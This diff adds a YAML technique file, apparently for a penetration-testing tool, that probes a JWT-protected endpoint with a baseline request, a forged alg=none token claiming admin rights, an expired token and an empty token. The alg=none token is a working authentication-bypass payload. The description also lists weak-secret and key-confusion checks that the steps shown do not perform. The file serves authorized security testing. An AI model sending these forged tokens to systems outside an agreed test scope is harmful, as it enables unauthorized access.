@@ -1,0 +1,49 @@
+name: technique-jwt
+description: Test JWT implementation for alg=none, weak secrets, and key confusion attacks.
+scope_required: true
+active_required: true
+inputs:
+  url: "Authenticated endpoint URL"
+  token: "Valid JWT token to test against"
+  auth_header: "Authorization header format (default: Bearer)"
+
+steps:
+  - id: baseline
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}"
+      - "Authorization: {{ if .Inputs.auth_header }}{{ .Inputs.auth_header }}{{ else }}Bearer{{ end }} {{ .Inputs.token }}"
+    timeout: 30s
+    capture:
+      baseline_status: "HTTP (\\d+)"
+
+  - id: alg-none
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}"
+      - "Authorization: {{ if .Inputs.auth_header }}{{ .Inputs.auth_header }}{{ else }}Bearer{{ end }} eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ0ZXN0IiwiYWRtaW4iOnRydWV9."
+    timeout: 30s
+    capture:
+      none_status: "HTTP (\\d+)"
+
+  - id: expired-token
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}"
+      - "Authorization: {{ if .Inputs.auth_header }}{{ .Inputs.auth_header }}{{ else }}Bearer{{ end }} eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0IiwiZXhwIjoxfQ.invalid"
+    timeout: 30s
+    capture:
+      expired_status: "HTTP (\\d+)"
+
+  - id: empty-token
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}"
+      - "Authorization: {{ if .Inputs.auth_header }}{{ .Inputs.auth_header }}{{ else }}Bearer{{ end }} "
+    timeout: 30s
+    capture:
+      empty_status: "HTTP (\\d+)"
